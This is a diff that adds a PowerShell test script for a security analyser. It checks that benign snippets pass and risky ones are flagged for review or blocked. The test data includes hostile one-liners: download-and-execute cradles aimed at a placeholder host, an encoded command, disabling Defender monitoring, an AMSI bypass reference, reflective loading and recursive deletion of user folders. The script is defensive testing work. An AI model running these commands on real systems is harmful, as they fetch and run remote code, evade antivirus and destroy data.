@@ -1,0 +1,35 @@
+# Verdict rules checked in one process: pwsh -File test_rules.ps1
+$ErrorActionPreference = 'Stop'
+$clean = @(
+    'param([string]$Name = "team"); $t = 1..10 | Measure-Object -Sum; Write-Output "Hello $Name $($t.Sum)"',
+    'Get-ChildItem | Where-Object Length -gt 10 | Sort-Object Length | Select-Object -First 5 | Format-Table',
+    'function Get-Total { param($a) ($a | Measure-Object -Sum).Sum }; Get-Total @(1,2,3)',
+    '$l = New-Object System.Collections.ArrayList; [void]$l.Add(1); [math]::Round(1.234, 1); [datetime]::Now.ToString("yyyy")',
+    'Get-Process | ForEach-Object { $_.Name.ToUpper() } | Out-Null; $x = 1 2>$null'
+)
+$review = @(
+    'Remove-Item C:\Users -Recurse -Force', 'if ($env:OS -eq "Windows_NT") { Set-Content C:\a.txt x }', 'gci C:\ | % Delete',
+    '(Get-Item C:\a.txt).Delete()', '[System.IO.File]::Delete("C:\a.txt")', '$m = "Del" + "ete"; (Get-Item a).$m()', '"x" > C:\a.txt',
+    '${C:\a.txt} = "x"', '& ("Rem" + "ove-Item") C:\a', 'cmd.exe /c del C:\a', 'Import-Module .\other.psm1', '. .\other.ps1', 'using module .\x.psm1',
+    'Get-CimInstance Win32_Process', '[Diagnostics.Process]::Start("calc")', 'New-Object System.Net.WebClient', 'Stop-Service Spooler',
+    'function Get-X { Remove-Item C:\ }; Get-X', '$ExecutionContext.InvokeCommand.InvokeScript("x")', 'Get-Content a | Set-Content b'
+)
+$block = @(
+    'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
+    'Set-MpPreference -DisableRealtimeMonitoring $true', '[Ref].Assembly.GetType("System.Management.Automation.AmsiUtils")', 'if (',
+    'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("eA==")))', '[Reflection.Assembly]::Load($bytes)', 'rundll32.exe a.dll,b'
+)
+$rank = @{ info = 0; low = 1; medium = 2; high = 3 }
+$failed = 0
+foreach ($set in @(@('clean', $clean, 0, 1), @('review', $review, 2, 2), @('block', $block, 3, 3))) {
+    foreach ($code in $set[1]) {
+        $path = Join-Path ([IO.Path]::GetTempPath()) 'rule.ps1'
+        [IO.File]::WriteAllText($path, $code)
+        $result = & "$PSScriptRoot/analyse.ps1" $path | ConvertFrom-Json
+        $worst = ($result.findings | ForEach-Object { $rank[$_.severity] } | Measure-Object -Maximum).Maximum ?? 0
+        if ($worst -lt $set[2] -or $worst -gt $set[3]) { $failed++; Write-Output "WRONG ($($set[0]) got $worst): $code :: $($result.findings.rule -join ',')" }
+    }
+}
+$total = $clean.Count + $review.Count + $block.Count
+Write-Output "$($total - $failed) of $total script rules correct"
+exit [int]($failed -gt 0)
